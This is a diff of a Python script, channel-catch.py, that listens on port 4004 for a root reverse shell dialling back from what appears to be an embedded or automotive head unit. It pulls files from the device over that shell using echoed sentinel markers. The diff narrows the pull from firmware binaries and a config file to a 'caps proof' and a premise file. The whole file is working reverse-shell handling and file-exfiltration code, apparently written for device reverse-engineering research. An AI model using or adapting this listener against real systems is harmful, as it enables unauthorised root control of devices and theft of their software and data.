@@ -1,18 +1,13 @@
 import socket, time, base64, os, hashlib, re
 # channel-catch.py — Pi side of the root-channel uptime channel. Listens :4004, catches the full-caps
-# reverse shell root-channel dials back, and pulls the fc harvest from /var/opt/swmp/mbtk/fc (persistent,
-# survives reboot) via raw cat over the channel (reliable for the ~10MB binaries the one-shot
-# base64 pull couldn't move). Leaves root-channel running (it's the uptime channel); only closes our socket.
+# reverse shell root-channel dials back, and pulls the caps proof (fc_caps.txt + premise.txt) from
+# /tmp/mbtk_fc over the channel. Leaves root-channel running (it's the uptime channel); only closes our socket.
 PORT=4004
 OUT=os.environ.get("FC_OUT",os.path.expanduser("~/mbtk_artifacts/fc"))
-SRC=os.environ.get("FC_SRC","/var/opt/swmp/mbtk/fc")
-FILES=[  # (hu_filename, is_base64, out_name)
+SRC=os.environ.get("FC_SRC","/tmp/mbtk_fc")
+FILES=[  # (hu_filename, is_base64, out_name) — caps proof + premise only; RE files are pulled via utils/pull.sh
  ("fc_caps.txt",False,"fc_caps.txt"),
- ("fc_harvest.txt",False,"fc_harvest.txt"),
  ("premise.txt",False,"premise.txt"),
- ("_var_opt_swmp_pss_config.cfg.b64",True,"pss_config.cfg"),
- ("_opt_sys_bin_SysAct.b64",True,"SysAct"),
- ("_opt_sys_bin_GDVariantCodingService.b64",True,"GDVariantCodingService"),
 ]
 def recvb(conn,end,dl=600):
     conn.settimeout(5); buf=b""; em=end.encode(); t=time.time()+dl
@@ -39,7 +34,7 @@ def sh(conn,cmd,wait=2,cap=1_000_000):
 def pull(conn,hu,is_b64,out):
     src=f"{SRC}/{hu}"; tag=re.sub(r'\W','_',out); Sl="@@S_"+tag+"@@"; El="@@E_"+tag+"@@"
     # markers from shell vars -> the literal sentinel appears ONLY in real output, never in the echoed command line.
-    # (raw cat, not base64, is deliberate here: these are the ~10MB harvest files the one-shot base64 pull couldn't move.)
+    # (raw cat over the channel; these are small text files — the caps proof + premise.)
     conn.sendall((f"A=@@; B=@@; echo ${{A}}S_{tag}${{B}}; cat {src} 2>/dev/null; echo ${{A}}E_{tag}${{B}}\n").encode())
     blob=recvb(conn,El).decode("utf-8","replace")
     i=blob.rfind(Sl); j=blob.find(El,i+len(Sl)) if i>=0 else -1
